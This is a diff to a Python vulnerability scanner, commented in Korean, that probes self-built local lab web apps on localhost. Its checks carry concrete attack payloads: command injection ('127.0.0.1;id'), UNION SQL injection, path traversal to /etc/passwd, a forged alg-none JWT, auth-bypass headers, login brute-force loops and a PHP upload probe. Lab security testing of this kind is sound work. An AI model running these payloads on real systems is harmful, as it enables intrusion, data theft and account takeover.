@@ -3,7 +3,7 @@
 """
 ASM(공격 표면 관리) 스캐닝 파이프라인 — 로컬 격리 랩 전용
 ==========================================================
-대상(이 세 곳만, 전부 내가 구축한 로컬 격리 타깃):
+대상(전부 내가 구축한 로컬 격리 타깃. --only 로 일부만 점검):
   - localhost:8083  NEXUS 통합계정   → Credential Stuffing + API 인증우회
   - localhost:8084  ShareHub (PHP)   → 파일업로드 웹셸(PHP2Shell) + OS 명령어 주입
   - localhost:8085  DevTools (Node)  → OS 명령어 주입 RCE (child_process)
@@ -17,8 +17,8 @@ ASM(공격 표면 관리) 스캐닝 파이프라인 — 로컬 격리 랩 전용
   5) Diff         이전 baseline 과 비교해 신규 포트/엔드포인트/취약점만 추출
 
 사용법:
-  python main.py                 # 세 타깃 전체, Tier A(순수 Python)
-  python main.py --only 8084     # 특정 포트만
+  python main.py                 # 전체 타깃, Tier A(순수 Python)
+  python main.py --only 8080     # ACME 단독(리포트/검증표의 18건 재현)
   python main.py --nuclei        # nuclei(Docker) 템플릿 점검 추가 (이미지 없으면 안내만)
   python main.py --nuclei --allow-pull
 """
@@ -31,12 +31,15 @@ except Exception:
     pass
 
 # ───────────────────────────────────────────────────────────────────────────
-# 설정 — 점검 대상(세 곳)만 정의. 8080/8081/8082 는 의도적으로 제외.
+# 설정 — 랩 타깃. 기본은 전체. --only 로 일부만 점검.
+#   (예: `python main.py --only 8080`  → ACME 단독 점검, 리포트/검증표의 18건 재현)
 # ───────────────────────────────────────────────────────────────────────────
 TARGETS = [
-    {"host": "localhost", "port": 8083, "name": "NEXUS",    "type": "web_auth"},   # 스터핑 + 인증우회
-    {"host": "localhost", "port": 8084, "name": "ShareHub", "type": "php_rce"},    # 파일업로드 웹셸 + 명령주입
-    {"host": "localhost", "port": 8085, "name": "DevTools", "type": "node_rce"},   # Node 명령주입 RCE
+    {"host": "localhost", "port": 8080, "name": "ACME",      "type": "web_auth"},        # 인증·인가 우회 + 스터핑 + IDOR + SQLi
+    {"host": "localhost", "port": 8081, "name": "OpenBoard", "type": "web_inject"},      # SQLi + Path Traversal (Stored XSS는 비파괴상 수동전용)
+    {"host": "localhost", "port": 8083, "name": "NEXUS",     "type": "web_auth_nexus"},  # 스터핑 + API 인증우회
+    {"host": "localhost", "port": 8084, "name": "ShareHub",  "type": "php_rce"},         # 파일업로드 웹셸 + 명령주입
+    {"host": "localhost", "port": 8085, "name": "DevTools",  "type": "node_rce"},        # Node 명령주입 RCE (child_process)
 ]
 HTTP_TIMEOUT = 5
 OUT_DIR = os.path.dirname(os.path.abspath(__file__))
@@ -112,9 +115,12 @@ EXPOSED_PATHS = ["/.git/config", "/.env", "/config.json", "/backup.sql", "/.DS_S
                  "/web.config", "/backup/", "/admin", "/robots.txt", "/static/app.js"]
 # 타깃 유형별로 열거해볼 엔드포인트
 ENDPOINTS = {
-    "web_auth":  ["/api/health", "/api/login", "/api/account/1", "/api/admin/accounts", "/api/me", "/login"],
-    "php_rce":   ["/", "/upload.php", "/tools.php", "/uploads/"],
-    "node_rce":  ["/", "/api/health", "/api/ping", "/api/dns"],
+    "web_auth":   ["/api/health", "/api/login", "/api/account/1", "/api/admin/users", "/api/me",
+                   "/login", "/employees", "/api/employees", "/payroll", "/api/payroll/1"],
+    "web_inject": ["/", "/search", "/download", "/api/health"],
+    "web_auth_nexus": ["/api/health", "/api/login", "/api/account/1", "/api/admin/accounts", "/api/me", "/login"],
+    "php_rce":    ["/", "/upload.php", "/tools.php", "/uploads/"],
+    "node_rce":   ["/", "/api/health", "/api/ping", "/api/dns"],
 }
 
 def fingerprint(a):
@@ -178,7 +184,116 @@ def common_checks(a):
         except Exception: pass
 
 def check_web_auth(a):
-    """NEXUS(8083): Credential Stuffing + API 인증우회."""
+    """ACME(8080): Credential Stuffing + API 인증·인가 우회 + IDOR + SQLi."""
+    base = a["url"].rstrip("/")
+    # 계정 열거 + 속도제한 부재(스터핑)
+    try:
+        r_no = requests.post(base + "/api/login", json={"username": "____nouser____", "password": "x"}, timeout=HTTP_TIMEOUT)
+        r_bad = requests.post(base + "/api/login", json={"username": "admin", "password": "x"}, timeout=HTTP_TIMEOUT)
+        if r_no.text != r_bad.text:
+            add(a, "USER-ENUM", "계정 열거: 응답 차이로 계정 존재 여부 노출", "medium", "no-user≠bad-pw")
+        codes = [requests.post(base + "/api/login", json={"username": "admin", "password": "x%d" % i},
+                               timeout=HTTP_TIMEOUT).status_code for i in range(8)]
+        if codes.count(429) == 0 and codes.count(401) >= 6:
+            add(a, "NO-RATELIMIT", "로그인 속도제한/계정잠금 부재 → Credential Stuffing 가능", "high",
+                "8회 연속 실패 모두 401(429/잠금 없음)")
+    except Exception: pass
+    # 인증우회: 백도어 헤더(X-Debug-Auth) / 무효 Bearer
+    try:
+        if requests.get(base + "/api/account/1", headers={"X-Debug-Auth": "1"}, timeout=HTTP_TIMEOUT).status_code == 200:
+            add(a, "AUTHZ-BACKDOOR", "API 인증 백도어 헤더(X-Debug-Auth:1) 우회", "critical", "/api/account/1")
+    except Exception: pass
+    try:
+        if requests.get(base + "/api/account/1", headers={"Authorization": "Bearer INVALID"}, timeout=HTTP_TIMEOUT).status_code == 200:
+            add(a, "AUTH-BYPASS", "무효 Bearer 토큰 수락(토큰 유효성 미검증)", "critical", "/api/account/1")
+    except Exception: pass
+    # 인가우회: 권한 헤더 조작(X-User-Role:admin)으로 관리자 API → 평문 비번 유출
+    try:
+        r = requests.get(base + "/api/admin/users", headers={"X-User-Role": "admin"}, timeout=HTTP_TIMEOUT)
+        if r.status_code == 200 and "password" in r.text:
+            add(a, "AUTHZ-HEADER", "권한 헤더 조작(X-User-Role:admin)으로 관리자 API 접근(평문 비번 유출)", "critical", "/api/admin/users")
+    except Exception: pass
+    # JWT alg:none
+    try:
+        import base64 as b64
+        hdr = b64.urlsafe_b64encode(b'{"alg":"none","typ":"JWT"}').rstrip(b"=").decode()
+        pl = b64.urlsafe_b64encode(b'{"sub":"atk","role":"admin"}').rstrip(b"=").decode()
+        r = requests.get(base + "/api/me", headers={"Authorization": "Bearer %s.%s." % (hdr, pl)}, timeout=HTTP_TIMEOUT)
+        if r.status_code == 200 and "admin" in r.text:
+            add(a, "JWT-ALG-NONE", "JWT alg:none 서명 우회(role 위조)", "critical", "/api/me")
+    except Exception: pass
+    # 인증 없는 민감 API
+    for p in ["/api/users", "/api/config", "/api/debug"]:
+        try:
+            if requests.get(base + p, timeout=HTTP_TIMEOUT).status_code == 200:
+                add(a, "UNAUTH-API", "인증 없는 민감 API 노출: %s" % p, "high", "%s → 200" % p)
+        except Exception: pass
+    # IDOR: 급여 id 변경으로 타 직원 조회(백도어 헤더로 인증우회 후)
+    try:
+        r1 = requests.get(base + "/api/payroll/1", headers={"X-Debug-Auth": "1"}, timeout=HTTP_TIMEOUT)
+        r2 = requests.get(base + "/api/payroll/2", headers={"X-Debug-Auth": "1"}, timeout=HTTP_TIMEOUT)
+        if r1.status_code == 200 and r2.status_code == 200 and r1.text != r2.text:
+            add(a, "IDOR", "IDOR: /api/payroll/<id> id 변경으로 타 직원 급여·계좌 열람", "high", "payroll/1≠payroll/2")
+    except Exception: pass
+    # SQLi: 직원검색 UNION 센티넬 추출(인증없는 /api/employees)
+    try:
+        sentinel = "ASMSQLI_SENTINEL"
+        q = "zz%%' UNION SELECT 1,'%s','x','x','x','x','x','x','x','x'-- " % sentinel
+        r = requests.get(base + "/api/employees", params={"q": q}, timeout=HTTP_TIMEOUT)
+        if sentinel in r.text:
+            add(a, "SQLI", "SQL Injection(UNION): /api/employees?q= 로 임의 데이터 추출", "critical",
+                "UNION 센티넬 반환 확인")
+    except Exception: pass
+
+def check_php_rce(a):
+    """ShareHub(8084): OS 명령어 주입 + 무검증 파일업로드 웹셸(PHP2Shell)."""
+    base = a["url"].rstrip("/")
+    # (1) OS 명령어 주입: host=127.0.0.1;id → uid= 출력되면 성공
+    try:
+        r = requests.get(base + "/tools.php", params={"host": "127.0.0.1;id"}, timeout=HTTP_TIMEOUT)
+        if re.search(r"uid=\d+\(", r.text):
+            add(a, "CMD-INJECTION", "OS 명령어 주입: /tools.php?host= (;id 실행)", "critical", "uid= 출력 확인")
+    except Exception: pass
+    # (2) 무검증 파일 업로드 → PHP 실행(RCE). 비파괴: system() 없이 마커만 echo 해 '실행 가능'만 증명.
+    try:
+        tok = "ASMRCE" + secrets.token_hex(4)
+        fname = "asm_probe_%s.php" % secrets.token_hex(3)
+        payload = "<?php echo '%s'; ?>" % tok           # 무해: 마커 출력만(명령 실행 안 함)
+        requests.post(base + "/upload.php", files={"file": (fname, payload, "application/x-php")}, timeout=HTTP_TIMEOUT)
+        r = requests.get(base + "/uploads/" + fname, timeout=HTTP_TIMEOUT)
+        if tok in r.text:
+            add(a, "UPLOAD-RCE", "무검증 파일 업로드 → PHP 웹셸 실행 가능(PHP2Shell)", "critical",
+                "업로드한 .php 가 서버에서 실행됨(마커 반환): /uploads/%s" % fname)
+    except Exception: pass
+
+def check_web_inject(a):
+    """OpenBoard(8081): SQL Injection + Path Traversal.
+    (Stored XSS는 댓글 쓰기=비파괴 원칙 위반이라 자동 스캔 제외 → Burp 수동 점검 전용)"""
+    base = a["url"].rstrip("/")
+    # SQL Injection: 게시글 검색 UNION 센티넬 추출
+    try:
+        sentinel = "ASMSQLI_SENTINEL"
+        q = "zz%%' UNION SELECT 1,'%s','x'-- " % sentinel
+        r = requests.get(base + "/search", params={"q": q}, timeout=HTTP_TIMEOUT)
+        if sentinel in r.text:
+            add(a, "SQLI", "SQL Injection(UNION): /search?q= 로 임의 데이터 추출", "critical", "UNION 센티넬 반환 확인")
+        elif re.search(r"(sql|syntax|sqlite|operationalerror)", r.text, re.I):
+            add(a, "SQLI", "SQL Injection(오류 기반): /search?q= 에서 SQL 오류 노출", "high", "SQL 오류 메시지")
+    except Exception: pass
+    # Path Traversal: 파일 다운로드로 공개 경로 밖 파일 열람
+    try:
+        normal = requests.get(base + "/download", params={"file": "notice.txt"}, timeout=HTTP_TIMEOUT)
+        trav = requests.get(base + "/download", params={"file": "../../../../etc/passwd"}, timeout=HTTP_TIMEOUT)
+        if trav.status_code == 200 and "root:" in trav.text:
+            add(a, "PATH-TRAVERSAL", "Path Traversal: /download?file=../ 로 시스템 파일(/etc/passwd) 열람", "high",
+                "../../../../etc/passwd → root: 포함")
+    except Exception: pass
+    # Stored XSS 는 비파괴 원칙상 자동 미수행 — 수동(Burp) 전용임을 기록
+    add(a, "XSS-MANUAL-NOTE", "Stored XSS(댓글)는 쓰기가 필요해 자동 스캔 제외 → Burp 수동 점검 대상", "info",
+        "/post/<id>/comment (비파괴 원칙상 자동 미수행)")
+
+def check_web_auth_nexus(a):
+    """NEXUS(8083): Credential Stuffing + API 인증우회(ACME와 헤더/엔드포인트 명칭만 다름)."""
     base = a["url"].rstrip("/")
     # 계정 열거 + 속도제한 부재(스터핑)
     try:
@@ -222,27 +337,6 @@ def check_web_auth(a):
             add(a, "IDOR", "IDOR: /api/account/<id> id 변경으로 타 사용자 정보 열람", "high", "account/1≠account/2")
     except Exception: pass
 
-def check_php_rce(a):
-    """ShareHub(8084): OS 명령어 주입 + 무검증 파일업로드 웹셸(PHP2Shell)."""
-    base = a["url"].rstrip("/")
-    # (1) OS 명령어 주입: host=127.0.0.1;id → uid= 출력되면 성공
-    try:
-        r = requests.get(base + "/tools.php", params={"host": "127.0.0.1;id"}, timeout=HTTP_TIMEOUT)
-        if re.search(r"uid=\d+\(", r.text):
-            add(a, "CMD-INJECTION", "OS 명령어 주입: /tools.php?host= (;id 실행)", "critical", "uid= 출력 확인")
-    except Exception: pass
-    # (2) 무검증 파일 업로드 → PHP 실행(RCE). 비파괴: system() 없이 마커만 echo 해 '실행 가능'만 증명.
-    try:
-        tok = "ASMRCE" + secrets.token_hex(4)
-        fname = "asm_probe_%s.php" % secrets.token_hex(3)
-        payload = "<?php echo '%s'; ?>" % tok           # 무해: 마커 출력만(명령 실행 안 함)
-        requests.post(base + "/upload.php", files={"file": (fname, payload, "application/x-php")}, timeout=HTTP_TIMEOUT)
-        r = requests.get(base + "/uploads/" + fname, timeout=HTTP_TIMEOUT)
-        if tok in r.text:
-            add(a, "UPLOAD-RCE", "무검증 파일 업로드 → PHP 웹셸 실행 가능(PHP2Shell)", "critical",
-                "업로드한 .php 가 서버에서 실행됨(마커 반환): /uploads/%s" % fname)
-    except Exception: pass
-
 def check_node_rce(a):
     """DevTools(8085): child_process 명령어 주입 RCE."""
     base = a["url"].rstrip("/")
@@ -250,10 +344,9 @@ def check_node_rce(a):
         try:
             r = requests.get(base + ep, params={key: "127.0.0.1;id"}, timeout=HTTP_TIMEOUT)
             if re.search(r"uid=\d+\(", r.text):
-                sev = "critical"
                 root = "uid=0(root)" in r.text
                 add(a, "CMD-INJECTION", "Node 명령어 주입 RCE: %s?%s= (;id 실행%s)"
-                    % (ep, key, ", root" if root else ""), sev,
+                    % (ep, key, ", root" if root else ""), "critical",
                     "uid= 출력%s" % (" (root)" if root else ""))
         except Exception: pass
 
@@ -264,7 +357,8 @@ def assessment(a, use_nuclei=False, allow_pull=False):
     for key, cves in CVE_TABLE.items():
         if a.get("version", "").lower().startswith(key):
             for c in cves: add(a, c["id"], "알려진 이슈: " + c["note"], "medium", a["version"])
-    {"web_auth": check_web_auth, "php_rce": check_php_rce, "node_rce": check_node_rce}.get(a["type"], lambda x: None)(a)
+    {"web_auth": check_web_auth, "web_inject": check_web_inject, "web_auth_nexus": check_web_auth_nexus,
+     "php_rce": check_php_rce, "node_rce": check_node_rce}.get(a["type"], lambda x: None)(a)
     if use_nuclei:
         a["nuclei"] = run_nuclei(a["port"], allow_pull)
     order = {"critical": 4, "high": 3, "medium": 2, "low": 1, "info": 0}
@@ -364,8 +458,9 @@ def print_summary(inv, diff_res):
         for f in a["findings"]:
             rows.append((f["severity"], a["port"], a["name"], f["id"], f["title"]))
     rows.sort(key=lambda r: order.get(r[0], 0), reverse=True)
+    names = "/".join(a["name"] for a in inv["assets"]) or "-"
     print("\n" + "=" * 80)
-    print(" ASM 요약  —  대상 3곳 (NEXUS/ShareHub/DevTools)  (%s)" % inv["scan_time"])
+    print(" ASM 요약  —  대상: %s  (%s)" % (names, inv["scan_time"]))
     print("=" * 80)
     counts = {}
     for s, *_ in rows: counts[s] = counts.get(s, 0) + 1
@@ -402,7 +497,7 @@ def main():
     print("[2/5] Fingerprint — 기술스택 + 노출경로 + 엔드포인트 열거")
     for a in assets: fingerprint(a)
 
-    print("[3/5] Assessment — 공통 + 유형별(인증우회/스터핑·PHP RCE·Node RCE)")
+    print("[3/5] Assessment — 공통 + 유형별(web_auth 인증·인가우회/스터핑 · web_inject SQLi·Path Traversal · php_rce 웹셸·명령주입)")
     for a in assets: assessment(a, use_nuclei=args.nuclei, allow_pull=args.allow_pull)
 
     print("[4/5] Inventory — 구조화 JSON 생성")
